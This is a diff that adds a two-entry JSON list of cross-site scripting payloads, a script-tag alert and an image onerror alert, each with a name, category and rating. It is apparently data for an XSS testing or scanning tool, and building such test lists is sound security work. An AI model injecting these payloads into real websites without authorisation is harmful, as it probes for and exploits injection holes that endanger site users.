@@ -1,0 +1,4 @@
+[
+  {"name":"Basic Alert","category":"basic","payload":"<script>alert(1)</script>","rating":0},
+  {"name":"IMG XSS","category":"event","payload":"<img src=x onerror=alert(1)>","rating":0}
+]
